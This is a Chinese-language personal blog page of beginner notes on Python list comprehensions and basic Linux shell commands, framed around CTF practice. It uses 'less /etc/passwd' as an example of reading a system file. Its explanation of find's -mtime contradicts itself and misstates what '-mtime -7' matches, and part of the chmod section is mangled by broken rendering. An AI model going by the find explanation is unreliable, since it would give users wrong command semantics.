-<p>tuple 元组<br>tuple(…)<br>tuple(i for i in range(5))<br>不可变；括号直接写是生成器生成器 (x for x in …) 只能遍历一次，遍历完就空了<br>g &#x3D; (i for i in range(3))<br>print(list(g)) # [0,1,2]<br>print(list(g)) # [] 第二次拿不到了</p>
-<p>5.字符串表达式</p>
-<p>names &#x3D; [‘Bob’,’Tom’,’alice’,’Jerry’,’Wendy’,’Smith’]<br>new_names<br>&#x3D; [name.upper() for name in names if len(name)&gt;3]<br>print(new_names)<br>￼<br>输出：[‘ALICE’, ‘JERRY’, ‘WENDY’, ‘SMITH’]<br>这是列表推导式，我们拆开理解：<br>[ name.upper()   for name in names   if len(name)&gt;3 ]</p>
-<p>表达式        循环部分            条件过滤</p>
-<p>￼<br>￼names &#x3D; [‘Bob’,’Tom’,’alice’,’Jerry’,’Wendy’]</p>
-<p>new_names &#x3D; []<br>for name in names:<br> if len(name) &gt; 3:<br>     new_names.append(name.upper())<br>print(new_names)<br>￼<br>知识点小结<br>• len(字符串)：获取字符串字符个数<br>• .upper()：字符串方法，小写字母转大写，原字符串不变<br>• 列表推导式顺序：先循环 → 再判断 if 条件 → 满足才执行前面的表达式</p>
-<p>.upper() 字符串方法<br>作用：把字符串里所有英文字母全部转为大写，返回新字符串，原字符串不变。<br>⚠️ 只对英文字母生效；数字、符号、中文不受影响。<br>字符串是不可变类型！.upper() 不会修改原来的字符串，是生成新串。</p>
-<p>和配套方法一起记<br>• .lower()：全部转小写<br>• .capitalize()：首字母大写，其余小写<br>• .title()：每个单词首字母大写</p>
-<p>列表可以修改，而字符串和元组不能</p>
-<p><img src="/2026/11/27/%E8%AE%A1%E7%AE%97%E6%9C%BA%E7%BD%91%E7%BB%9C%E5%AD%A6%E4%B9%A0%E7%AC%94%E8%AE%B0-%E7%AC%AC%E4%BA%94%E7%AB%A0/%E5%B1%8F%E5%B9%95%E6%88%AA%E5%9B%BE-2026-11-27-190416.png" alt="屏幕截图 2026-11-27 190416"></p>
-
-      
-    </div>
-    <footer class="article-footer">
-      <a data-url="https://wangxinyi137.github.io/2026/11/27/%E8%AE%A1%E7%AE%97%E6%9C%BA%E7%BD%91%E7%BB%9C%E5%AD%A6%E4%B9%A0%E7%AC%94%E8%AE%B0-%E7%AC%AC%E4%BA%94%E7%AB%A0/" data-id="cmx3cy1xo00080k8f1as0ay26" data-title="计算机网络学习笔记-第五章" class="article-share-link"><span class="fa fa-share">分享</span></a>
-      
-      
-      
-    </footer>
-  </div>
-  
-</article>
-
-
-
-  
-    <article id="post-计算机网络学习笔记-第四章" class="h-entry article article-type-post" itemprop="blogPost" itemscope itemtype="https://schema.org/BlogPosting">
-  <div class="article-meta">
-    <a href="/2026/11/27/%E8%AE%A1%E7%AE%97%E6%9C%BA%E7%BD%91%E7%BB%9C%E5%AD%A6%E4%B9%A0%E7%AC%94%E8%AE%B0-%E7%AC%AC%E5%9B%9B%E7%AB%A0/" class="article-date">
-  <time class="dt-published" datetime="2026-11-27T01:50:00.000Z" itemprop="datePublished">2026-11-27</time>
-</a>
-    
-  <div class="article-category">
-    <a class="article-category-link" href="/categories/linux/">linux</a>
-  </div>
-
-  </div>
-  <div class="article-inner">
-    
-    
-      <header class="article-header">
-        
-  
-    <h1 itemprop="name">
-      <a class="p-name article-title" href="/2026/11/27/%E8%AE%A1%E7%AE%97%E6%9C%BA%E7%BD%91%E7%BB%9C%E5%AD%A6%E4%B9%A0%E7%AC%94%E8%AE%B0-%E7%AC%AC%E5%9B%9B%E7%AB%A0/">计算机网络学习笔记-第四章</a>
-    </h1>
-  
-
-      </header>
-    
-    <div class="e-content article-entry" itemprop="articleBody">
-      
-        <p>Day4:</p>
-<p><strong>linux</strong></p>
-<p>1.cd 命令（Linux&#x2F;Ubuntu）：绝对路径 vs 相对路径<br>cd &#x3D; change directory，切换目录的命令。</p>
-<p>a.绝对路径<br>cd &#x2F;path&#x2F;to&#x2F;directory<br>￼<br>✅ 特点：开头带 &#x2F;，代表从根目录 &#x2F; 开始，完整、唯一的地址，不管你现在在哪个文件夹，都能直接跳到目标位置。<br>举例：cd  &#x2F;home&#x2F;ubuntu&#x2F;Desktop<br>意思：直接去根目录下 → home → ubuntu → Desktop，无论当前在哪都生效</p>
-<p>b.相对路径<br>cd relative&#x2F;path&#x2F;to&#x2F;directory<br>￼<br>✅ 特点：前面没有 &#x2F;，是相对于你当前所在文件夹去找目标，起点是当前目录。<br>举例：你现在在 &#x2F;home&#x2F;ubuntu，执行 cd Desktop&#x2F;test<br>意思：在当前目录里，找 Desktop 文件夹，再进里面的 test</p>
-<p><img src="/2026/11/27/%E8%AE%A1%E7%AE%97%E6%9C%BA%E7%BD%91%E7%BB%9C%E5%AD%A6%E4%B9%A0%E7%AC%94%E8%AE%B0-%E7%AC%AC%E5%9B%9B%E7%AB%A0/2026-11-25-150755.png" alt="屏幕截图 2026-11-25 150755"></p>
-<p>2.mkdir 命令</p>
-<p>作用：创建目录（文件夹）<br>语法：</p>
-<p>mkdir [选项] 目录名</p>
-<p>常用例子</p>
-<p>a.创建单个文件夹</p>
-<p>mkdir test</p>
-<p>b.一次性创建多个文件夹</p>
-<p>mkdir a b c</p>
-<p>-p  递归创建多层目录（最常用）<br>如果上级文件夹不存在，普通mkdir会报错，加  -p  自动建好父目录</p>
-<p>mkdir -p one&#x2F;two&#x2F;three</p>
-<p>常用选项</p>
-<ul>
-<li>-p ：递归创建，父目录不存在则自动创建；目录已存在也不会报错</li>
-<li>-v ：显示创建过程（verbose，打印提示）</li>
-</ul>
-<p>mkdir -pv demo&#x2F;inner</p>
-<p>易错点</p>
-<p>❌  mkdir one&#x2F;two  不加  -p ：如果one不存在，命令报错<br>✅  mkdir -p one&#x2F;two ：one不存在就先建one，再建two</p>
-<p>3.cp 命令</p>
-<p>作用：复制文件或者目录<br>语法：cp [选项] 源 目标</p>
-<p>注意：cp 是 copy 的缩写；默认只能复制文件，不能直接复制文件夹</p>
-<p>示例</p>
-<ol>
-<li>复制文件</li>
-</ol>
-<p>cp 1.txt 2.txt</p>
-<p>把1.txt复制一份，命名为2.txt</p>
-<p>cp 1.txt &#x2F;tmp&#x2F;</p>
-<p>把1.txt复制到&#x2F;tmp目录里，名字不变</p>
-<ol start="2">
-<li>复制目录（文件夹）👉 必须加  -r  &#x2F;  -R</li>
-</ol>
-<p>cp -r testdir newdir</p>
-<p>把testdir整个文件夹复制成newdir</p>
-<p>常用参数</p>
-<ul>
-<li>-r  &#x2F;  -R ：递归复制目录（里面所有子文件、子文件夹一起复制）</li>
-<li>-i ：覆盖前询问（interactive）</li>
-</ul>
-<p>cp -i 1.txt 2.txt</p>
-<ul>
-<li>-v ：显示复制详情</li>
-</ul>
-<p>cp -v 1.txt &#x2F;tmp&#x2F;</p>
-<p>重点易错</p>
-<ol>
-<li>不加  -r  复制文件夹 → 报错</li>
-<li>目标如果已经存在同名文件，默认直接覆盖，不会提醒</li>
-<li>区分 cp 和 mv：cp 是复制（原文件还在）；mv 是移动（原文件没了）</li>
-</ol>
-<p>4.mv 命令</p>
-<p>作用：移动文件&#x2F;目录，也可以用来重命名<br>语法：mv [选项] 源 目标</p>
-<p>特点：移动，源文件不会保留（和cp复制区分开）</p>
-<p>例子</p>
-<ol>
-<li>重命名（源和目标在同一个文件夹）</li>
-</ol>
-<p>mv old.txt new.txt</p>
-<p>(old.txt 改名叫 new.txt)</p>
-<p>2.移动文件到别的目录</p>
-<p>mv test.txt &#x2F;tmp&#x2F;</p>
-<p>(把 test.txt 移到 &#x2F;tmp 目录，名字不变)</p>
-<ol start="3">
-<li>移动整个文件夹</li>
-</ol>
-<p>mv dir1 dir2</p>
-<p>如果dir2不存在：dir1重命名为dir2</p>
-<p>如果dir2已经存在：把dir1放进dir2里面</p>
-<p>常用选项</p>
-<ul>
-<li>-i ：覆盖之前询问，防止误覆盖</li>
-</ul>
-<p>mv -i a.txt b.txt</p>
-<ul>
-<li>-v ：显示执行过程</li>
-</ul>
-<p>bash</p>
-<p>mv -v a.txt .&#x2F;ctf&#x2F;</p>
-<p>✅ 核心易错点</p>
-<ol>
-<li>mv不需要加-r移动文件夹！这是和cp最大区别</li>
-<li>目标不存在 → 重命名；目标是已存在目录 → 移入该目录</li>
-<li>默认直接覆盖同名文件，没有提示</li>
-</ol>
-<p>怎么防止误覆盖？</p>
-<p>加  -i  参数（i&#x3D;interactive，交互询问）</p>
-<p>cp -i 1.txt 2.txt</p>
-<p>如果存在同名文件，终端会问： overwrite ‘2.txt’?<br>输入  y  才覆盖，输入  n  取消。</p>
-<p>顺带对比 mv，mv 也是一样：不加  -i ，遇到同名文件直接覆盖，没有提示！</p>
-<p>cp 默认无交互，同名目标文件直接覆盖；加  -i  开启覆盖确认，适合保护文件。</p>
-<p>小提醒：Linux 里这种覆盖是比较危险的，一旦覆盖，普通手段很难恢复原来的数据。</p>
-<p>-v  参数（verbose，详细模式）<br>含义：执行命令时，在终端打印出这条命令到底做了什么操作不加  -v ：默默执行，成功了什么输出都没有，你看不到过程。加  -v ：输出操作日志，直观看到执行动作。</p>
-<p>mv -v 示例<br>mv -v a.txt ctf&#x2F;<br>renamed ‘a.txt’ -&gt; ‘ctf&#x2F;a.txt’<br>意思：把 a.txt 重命名（移动）到 ctf&#x2F;a.txt<br>mv -v old.txt new.txt<br>输出：renamed ‘old.txt’ -&gt; ‘new.txt’<br>cp -v 也一样（顺带对照记忆）<br>cp -v 1.txt &#x2F;tmp&#x2F;<br>输出：<br>‘1.txt’ -&gt; ‘&#x2F;tmp&#x2F;1.txt’ </p>
-<p>什么时候用  -v </p>
-<ol>
-<li>练习阶段：确认自己命令有没有生效、是不是移错&#x2F;复制错了（新手非常推荐）2. 批量移动、复制一堆文件：看哪些文件被处理了3. 写脚本的时候，加-v方便排错<br>对比<br>•  mv a.txt ctf&#x2F; ：成功的话，终端空空，无任何提示<br>•  mv -v a.txt ctf&#x2F; ：打印操作信息，告诉你它干了什么</li>
-</ol>
-<hr>
-<p>5.cat flag.txt</p>
-<ul>
-<li><code>cat</code>：读取文件内容并输出到终端</li>
-<li>作用：把 <code>flag.txt</code> 里面所有文字直接打印在屏幕上<blockquote>
-<p>适合小文件，文件太大刷屏一般不用cat，改用less</p>
-</blockquote>
-</li>
-</ul>
-<p>例子：</p>
-<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line"><span class="built_in">cat</span> 1.txt 2.txt &gt; all.txt</span><br></pre></td></tr></table></figure>
-
-
-<ul>
-<li>cat 1.txt 2.txt ：先依次读出1.txt、2.txt的内容</li>
-<li><blockquote>
-<p> 输出重定向：覆盖写入</p>
-</blockquote>
-</li>
-<li>含义：把两个文件的内容合起来，写到 all.txt<br>⚠️ 重点：如果all.txt本来就存在，里面原来的内容会被清空，换成新内容！</li>
-</ul>
-<p>cat 1.txt &gt;&gt; all.txt</p>
-<ul>
-<li><code>&gt;&gt;</code> 追加重定向：<strong>在文件末尾往后加内容，不会清空原来的</strong></li>
-<li>含义：读出1.txt内容，贴到all.txt的最后面<br>✅ 原来all.txt里的东西保留，新内容接在后面</li>
-</ul>
-<blockquote>
-<p>区分口诀：<br><code>&gt;</code> 覆盖（先删旧的，再写）<br><code>&gt;&gt;</code> 追加（旧的不动，往后加）</p>
-</blockquote>
-<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line"><span class="built_in">cat</span> -n flag.txt</span><br></pre></td></tr></table></figure>
-
-
-<ul>
-<li><p>-n ：number，给每一行加上行号，一起输出<br>示例输出：</p>
-<p>  1  flag{abc123}<br>  2  testline</p>
-</li>
-</ul>
-<p>只是显示的时候带行号，文件本身不会被修改，文件里不会真的多出数字。</p>
-<p>显示多个文件的内容：同时显示 file1 和 file2 的内容。<br>cat file1 file2<br>使用管道：将 cat 命令的输出作为另一个命令的输入。<br>cat filename | command<br>查看文件的最后几行：显示文件 filename 的最后 10 行。<br>cat filename | tail -n 10<br>使用 -n 选项显示行号：显示文件 filename 的内容，并在每行的前面加上行号。<br>cat -n filename </p>
-<p>6.tail -f log.txt</p>
-<ul>
-<li>tail ：默认查看文件末尾的内容</li>
-<li>-f  全称 follow，跟随、实时监听</li>
-<li>log.txt  要监控的文件</li>
-</ul>
-<p>作用</p>
-<p>不光把文件最后几行打印出来，程序会停在这里不退出，盯着这个文件。<br>只要别的程序往 log.txt 里面新增内容，新增的行会立刻自动刷到屏幕上。</p>
-<p>例子场景</p>
-<p>比如网站、靶机程序运行的时候，会不断往日志文件写新记录，用  tail -f  就能实时看日志。</p>
-<p>操作</p>
-<ul>
-<li>退出监听：按  Ctrl + C</li>
-</ul>
-<p>对比</p>
-<p>tail log.txt</p>
-<p>只看一次末尾内容，看完命令直接结束。</p>
-<p>tail -f log.txt</p>
-<p>持续监视，等待新内容。</p>
-<p>CTF 里有些题需要看动态回显日志、反弹shell日志经常会用到这个。</p>
-<p>7.less 命令<br>作用：分页查看文件内容，适合比较大的文件（文件太长，cat会一次性全部刷屏）语法：<br>less 文件名<br>示例：<br>less &#x2F;etc&#x2F;passwd<br>常用快捷键（进入less界面后用）<br>• 空格：向下翻一页<br>• b：向上翻一页<br>• 回车：向下翻一行<br>• ↑ ↓ 方向键：上下逐行移动<br>•  &#x2F;关键词 ：向下搜索这个关键词（CTF找flag很好用）输入  &#x2F;flag  回车，就跳到flag所在行；按  n  跳到下一个匹配结果<br>•  ?关键词 ：向上搜索<br>• q：退出less界面（一定要记！很多新手卡在里面退不出来）<br>常用参数<br>•  -n ：显示行号<br>less -n test.txt<br>•  -v ：显示特殊控制字符<br>和cat对比<br>•  cat ：一次性输出全部内容，看完直接回到终端；大文件刷屏，不方便回看<br>•  less ：打开一个阅读窗口，自由翻页、搜索，看完手动q退出</p>
-<p>8.ls | grep txt<br>拆开两部分 + 管道  | ：</p>
-<ol>
-<li>ls ：先执行，输出当前目录下所有文件、文件夹名称2.  |  管道符：把左边命令输出的结果，传给右边命令当作输入3.  grep txt ：接收传过来的内容，只保留包含  txt  的行<br>整体效果：列出当前目录里，文件名带有  txt  的文件。<br>举个例子，当前目录有这些文件：<br>1.txt exp.sh flag.png test.txt readme.md<br>执行  ls | grep txt ，输出：</li>
-</ol>
-<p>1.txttest.txt<br>⚠️ 重要区分：<br>•  ls *.txt  是 shell 匹配文件名；<br>•  ls | grep txt  是把ls的文本输出交给grep过滤。</p>
-<p>ls | grep -i TXT<br>加  -i ，忽略大小写，txt &#x2F; TXT 都能匹配到。</p>
-<p>Shell glob（通配符匹配）详细展开</p>
-<p>glob 是 Shell 自带的文件名模式匹配功能，只用来匹配文件、文件夹名字，不会读取文件内部内容。</p>
-<p>注意：glob 不是命令，是 bash 这类 shell 自带的解析规则。当你敲下命令回车，Shell 会优先解析通配符，再把匹配到的文件名传给后面的命令。</p>
-<p>9.三个核心通配符</p>
-<ol>
-<li><ul>
-<li>星号：匹配0个或者多个任意字符</li>
-</ul>
-</li>
-</ol>
-<p>ls *.txt</p>
-<p>含义：以  .txt  结尾的文件名</p>
-<ul>
-<li>✅  1.txt 、 flag.txt 、 test123.txt  匹配成功</li>
-<li>❌  txt.log 、 a.txt.bak （结尾不是.txt，不匹配）</li>
-</ul>
-<p>ls test*</p>
-<p>匹配名字以 test 开头： test 、 test1 、 testabc.txt </p>
-<ol start="2">
-<li>?  问号：严格匹配 1 个任意字符，不能多、不能少</li>
-</ol>
-<p>ls ?.txt</p>
-<p>文件名后缀前面只能有一个字符</p>
-<ul>
-<li>✅  a.txt 、 5.txt </li>
-<li>❌  ab.txt 、 hello.txt （前面字符数量不是1）</li>
-</ul>
-<ol start="3">
-<li>[]  方括号：匹配括号里任意一个字符（单选）</li>
-</ol>
-<p>ls [0-9].txt</p>
-<p>匹配： 0.txt 、 1.txt  …  9.txt </p>
-<p>ls [abx].txt</p>
-<p>匹配： a.txt 、 b.txt 、 x.txt </p>
-<p>区间写法：</p>
-<ul>
-<li>[a-z]  小写a到z</li>
-<li>[A-Z]  大写A到Z</li>
-</ul>
-<p>ls [^0-9].txt</p>
-<p>匹配文件名前面不是数字的单字符文件，如  a.txt </p>
-<p>命令： ls *.txt </p>
-<p>关键点： *  是 shell 处理的，不是 ls、cp、mv 这些命令自带功能！<br>所以  cp *.txt &#x2F;tmp&#x2F; 、 rm *.txt  全都能用 glob，原理一样。</p>
-<p>容易踩的坑</p>
-<ol>
-<li>glob 只匹配文件名，看不到文件里面的内容！<br> grep flag *.txt ：glob选出txt文件，然后grep去读这些文件内部找flag，这里分工不一样。</li>
-<li>如果没有任何文件满足匹配规则，shell不会替换，会把原样传给命令<br>目录没有  .txt  文件，执行  ls *.txt ，ls 会报错： No such file or directory </li>
-<li>glob 通配符不会匹配以  .  开头的隐藏文件（ .test.txt  默认不会被  *.txt  匹配）</li>
-</ol>
-<p>10.shell 是什么</p>
-<p>简单一句话：<br>Shell 就是你和 Linux 系统内核中间的“翻译官、命令解释器”</p>
-<p>Linux 内核才是真正管理硬件、文件、进程的底层程序，普通人不能直接和内核对话。<br>你在终端敲的命令（ ls 、 cp 、 grep ），交给 shell，由它翻译，传给内核执行；内核执行完，结果再通过 shell 返回到屏幕上给你看。</p>
-<p>举个直观流程</p>
-<p>你输入： ls </p>
-<ol>
-<li>Shell 读到你输入的  ls </li>
-<li>Shell 解析这条命令，告诉 Linux 内核：我要列出当前目录文件</li>
-<li>内核去查询文件信息，把结果返回</li>
-<li>Shell 把结果打印在终端</li>
-</ol>
-<p>常见的 Shell 种类</p>
-<ul>
-<li>bash：最常用！Kali、Ubuntu 默认就是 bash（我们现在一直在用）</li>
-<li>sh：最原始的shell</li>
-<li>zsh：很多人美化用的</li>
-</ul>
-<p>你打开的 Git Bash、Kali 的终端，本质就是跑了一个 bash。</p>
-<p>对比：</p>
-<p>bash</p>
-<p>ls | grep txt</p>
-<p>shell 只负责执行  ls ，然后把输出文本交给管道、交给 grep，没有提前做文件名匹配。</p>
-<p>11.grep 命令<br>作用：在文本里查找、过滤包含指定字符串的行，CTF、排查日志超级高频语法：<br>grep [选项] “要搜的内容” 文件名<br>基础示例<br>grep “flag” test.txt<br>含义：在  test.txt  中，找出所有带有  flag  的行并打印出来。<br>常用参数（重点记忆）</p>
-<ol>
-<li>-i  忽略大小写（ignore-case）<br>grep -i “Flag” test.txt<br> flag &#x2F; FLAG &#x2F; Flag  全都能匹配到</li>
-<li>-n  显示匹配内容所在的行号（number）<br>grep -n “flag” test.txt </li>
-<li>-r  递归搜索（recursive）✅ CTF最常用遍历这个目录以及里面所有子目录的全部文件，找关键词<br>grep -r “flag” .&#x2F;<br> .&#x2F;  代表当前目录</li>
-<li>-v  反向匹配（invert）输出不包含这个关键词的行<br>grep -v “flag” test.txt </li>
-<li>-o  只输出匹配到的那一段文字，不输出整行（only-matching）<br>grep -o “flag{.*}” test.txt<br>找flag的时候很好用<br>搭配管道  | （必考用法）<br>把前面命令的输出交给grep过滤<br>ls | grep txtps aux | grep python<br>易错小点<br>• 搜索内容没有空格时，引号可以不加；有空格、特殊符号，一定要加引号<br>• grep默认只搜索文本文件，二进制文件会提示（CTF里隐写文件要注意）</li>
-</ol>
-<p>12.符号模式 chmod 格式：</p>
-<p> chmod [角色][运算符][权限] 文件 </p>
-<p>角色：</p>
-<ul>
-<li>u  &#x3D; user 所有者</li>
-<li>g  &#x3D; group 用户组（同组）</li>
-<li>o  &#x3D; other 其他用户</li>
-<li>a  &#x3D; all 全部（u+g+o）</li>
-</ul>
-<p>运算符：</p>
-<ul>
-<li><ul>
-<li>：增加权限</li>
-</ul>
-</li>
-<li><ul>
-<li>：移除权限</li>
-</ul>
-</li>
-<li>&#x3D; ：直接设置为指定权限（覆盖原来的）</li>
-</ul>
-<p>权限： r 读， w 写， x 执行</p>
-<p>chmod u+x test.sh</p>
-<ul>
-<li><code>u</code>：所有者</li>
-<li><code>+x</code>：加上执行权限<br>✅ 含义：<strong>只给文件的所有者增加执行权限</strong>，组、其他人权限不变。</li>
-</ul>
-<ol start="2">
-<li><pre><code class="bash"> chmod g-w test.sh
- <figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br><span class="line">24</span><br><span class="line">25</span><br><span class="line">26</span><br><span class="line">27</span><br><span class="line">28</span><br><span class="line">29</span><br><span class="line">30</span><br><span class="line">31</span><br><span class="line">32</span><br><span class="line">33</span><br><span class="line">34</span><br><span class="line">35</span><br><span class="line">36</span><br><span class="line">37</span><br><span class="line">38</span><br><span class="line">39</span><br><span class="line">40</span><br><span class="line">41</span><br><span class="line">42</span><br><span class="line">43</span><br><span class="line">44</span><br><span class="line">45</span><br><span class="line">46</span><br><span class="line">47</span><br><span class="line">48</span><br><span class="line">49</span><br><span class="line">50</span><br><span class="line">51</span><br><span class="line">52</span><br><span class="line">53</span><br><span class="line">54</span><br><span class="line">55</span><br><span class="line">56</span><br></pre></td><td class="code"><pre><span class="line">  ```</span><br><span class="line"></span><br><span class="line"></span><br><span class="line">-  g ：同组用户</span><br><span class="line">-  -w ：删掉写权限</span><br><span class="line">✅ 含义：去掉同组用户的写权限，他们不能修改这个文件，其他权限保留原样。</span><br><span class="line"></span><br><span class="line">chmod o-r test.sh</span><br><span class="line">✅ 含义：**其他用户不能读取这个文件**。</span><br><span class="line"></span><br><span class="line">---</span><br><span class="line">### 对比数字模式的好处</span><br><span class="line">数字模式是一次性设置 u/g/o 整套权限；</span><br><span class="line">符号模式是**局部微调**，只改你指定那一项，别的权限不动，适合小改动。</span><br><span class="line"></span><br><span class="line">举个组合例子：</span><br><span class="line">​```bash</span><br><span class="line">chmod u+x,g-w,o-r test.sh</span><br><span class="line"> </span><br><span class="line"></span><br><span class="line">一条命令同时完成上面三个操作。</span><br><span class="line"></span><br><span class="line">数字模式核心规则：三位数，顺序固定 u g o</span><br><span class="line"></span><br><span class="line"> chmod ABC 文件名 </span><br><span class="line"></span><br><span class="line">- 第一位数字 A → u（user，文件所有者）</span><br><span class="line">- 第二位数字 B → g（group，所属用户组）</span><br><span class="line">- 第三位数字 C → o（other，其他所有人）</span><br><span class="line"></span><br><span class="line">每一位数字，都是  r(4)+w(2)+x(1)  相加的结果</span><br><span class="line"></span><br><span class="line">- r=4，w=2，x=1</span><br><span class="line">- 不需要的权限就加0</span><br><span class="line">举例子</span><br><span class="line"></span><br><span class="line"> chmod 755 test.sh </span><br><span class="line"></span><br><span class="line">1. 7 = 4+2+1 → u：rwx 所有者：读、写、执行</span><br><span class="line">2. 5 = 4+0+1 → g：r-x 同组：读、执行，不能写</span><br><span class="line">3. 5 = 4+0+1 → o：r-x 其他人：读、执行，不能写</span><br><span class="line"></span><br><span class="line"> chmod 644 1.txt </span><br><span class="line"></span><br><span class="line">1. 6 = 4+2+0 → u：rw- 所有者：读、写</span><br><span class="line">2. 4 = 4+0+0 → g：r-- 同组：只读</span><br><span class="line">3. 4 = 4+0+0 → o：r-- 其他人：只读</span><br><span class="line"></span><br><span class="line"> chmod 600 key.txt </span><br><span class="line"></span><br><span class="line">1. 6 = 4+2 → u：rw-</span><br><span class="line">2. 0 = 0 → g：--- 无任何权限</span><br><span class="line">3. 0 = 0 → o：--- 无任何权限</span><br><span class="line">👉 只有自己能读写，别人完全碰不到</span><br><span class="line"></span><br><span class="line"></span><br></pre></td></tr></table></figure>
-</code></pre>
-</li>
-</ol>
-<p>13.ip a</p>
-<ul>
-<li><code>ip</code>：网络管理命令；<code>a</code> 是 <code>address</code> 的简写，代表地址</li>
-<li>作用：列出本机所有网卡信息：网卡名、IP地址、MAC地址</li>
-<li>说明：<code>ifconfig</code> 是旧版本命令，很多新版Linux默认不装，<strong>推荐用 ip a</strong></li>
-<li>常见看到：<code>127.0.0.1</code> 本地回环地址（本机自己访问自己）、网卡如 <code>eth0</code> &#x2F; <code>ens33</code> 的内网IP</li>
-</ul>
-<p>13.ping baidu.com</p>
-<ul>
-<li>ping 使用 ICMP 协议，用来测试两台机器之间网络通不通、延迟多少</li>
-<li>执行后会持续不断发包，不会自动停下</li>
-<li>停止：按下  Ctrl + C </li>
-<li>示例：能收到回复 &#x3D; 网络连通；请求超时 &#x3D; 不通</li>
-</ul>
-<p>14.curl <a target="_blank" rel="noopener" href="http://127.0.0.1/">http://127.0.0.1</a></p>
-<ul>
-<li>curl：发送网络请求、获取网页内容的工具（CTF Web高频！）</li>
-<li><code>127.0.0.1</code> 本机回环地址，就是访问自己本机上跑的Web服务</li>
-<li>效果：把网页源代码直接输出在终端上</li>
-<li>用处：不用浏览器，在终端访问web页面、传参数、测试接口</li>
-</ul>
-<p>15.wget <a target="_blank" rel="noopener" href="https://xxx.zip/">https://xxx.zip</a></p>
-<ul>
-<li>wget：下载工具</li>
-<li>作用：把网上这个链接的文件（这里是zip压缩包）下载到当前目录</li>
-<li>下载完成后，文件就保存在你现在所在的文件夹里</li>
-</ul>
-<p>简单对比 curl 和 wget</p>
-<ul>
-<li>curl：侧重请求、看返回内容（看网页、测试接口）</li>
-<li>wget：侧重下载保存文件</li>
-</ul>
-<p> ip a  查看网卡IP信息，替代ifconfig； ping  测试网络连通性； curl  在终端发起HTTP请求，常用于Web测试； wget  用来下载网络文件。</p>
-<p>16.whoami         # 查看当前登录是谁，判断是否root<br>17.uname -a       # 内核、系统信息<br>18.df -h          # 磁盘占用<br>19.free -h        # 内存占用<br>20.history        # 查看敲过的历史命令<br>21.clear          # 清屏（快捷键Ctrl+L）</p>
-<p>22.pwd  #查看当前工作路径</p>
-<p>23</p>
-<p>.pc #</p>
-<p>.<img src="/image-20261129103212944.png" alt="image-20261129103212944" style="zoom:25%;" /></p>
-<img src="/image-20261129103427030.png" alt="image-20261129103427030" style="zoom:25%;" />
-
-
-
-<p>c.ps -u root</p>
-<p>d.ps aux |awk ‘{print $1}’</p>
-<p>24.touch 创建新文件</p>
-<p>25 ls 查看当前目录下的文件，子目录</p>
-<p>ls -l查看详细信息</p>
-<p>ls -la查看详细隐藏信息 </p>
-<p>26 .find  </p>
-<p>Linux find 命令用于在指定目录下查找文件和目录。</p>
-<p>它可以使用不同的选项来过滤和限制查找的结果。</p>
-<h3 id="语法"><a href="#语法" class="headerlink" title="语法"></a>语法</h3><figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">find [路径] [匹配条件] [动作]</span><br></pre></td></tr></table></figure>
-
-<p>参数说明 :<br>路径 是要查找的目录路径，可以是一个目录或文件名，也可以是多个路径，多个路径之间用空格分隔，如果未指定路径，则默认为当前目录。</p>
-<p>-name pattern：按文件名查找，支持使用通配符 * 和 ?。<br>-type type：按文件类型查找，可以是 f（普通文件）、d（目录）、l（符号链接）等。<br>-size [+-]size[cwbkMG]：按文件大小查找，支持使用 + 或 - 表示大于或小于指定大小，单位可以是 c（字节）、w（字数）、b（块数）、k（KB）、M（MB）或 G（GB）。<br>-mtime days：按修改时间查找，支持使用 + 或 - 表示在指定天数前或后，days 是一个整数表示天数。<br>-user username：按文件所有者查找。<br>-group groupname：按文件所属组查找。</p>
-<p>动作: 可选的，用于对匹配到的文件执行操作，比如删除、复制等。<br>find 命令中用于时间的参数如下：<br>-amin n：查找在 n 分钟内被访问过的文件。<br>-atime n：查找在 n<em>24 小时内被访问过的文件。<br>-cmin n：查找在 n 分钟内状态发生变化的文件（例如权限）。<br>-ctime n：查找在 n</em>24 小时内状态发生变化的文件（例如权限）。<br>-mmin n：查找在 n 分钟内被修改过的文件。<br>-mtime n：查找在 n*24 小时内被修改过的文件。<br>在这些参数中，n 可以是一个正数、负数或零。正数表示在指定的时间内修改或访问过的文件，负数表示在指定的时间之前修改或访问过的文件，零表示在当前时间点上修改或访问过的文件。<br>正数应该表示时间之前，负数表示时间之内。<br>例如：-mtime 0 表示查找今天修改过的文件，-mtime -7 表示查找一周以前修改过的文件。<br>关于时间 n 参数的说明：<br>+n：查找比 n 天前更早的文件或目录。<br>-n：查找在 n 天内更改过属性的文件或目录。<br>n：查找在 n 天前（指定那一天）更改过属性的文件或目录。</p>
-<p>实例<br>查找当前目录下名为 file.txt 的文件：<br>find . -name file.txt</p>
-<p>27.tar</p>
-<p>语法<br>tar [options] -f archive.tar [files…]<br>-f archive.tar：指定归档文件的名称。<br>[files…]：要打包的文件和目录。</p>
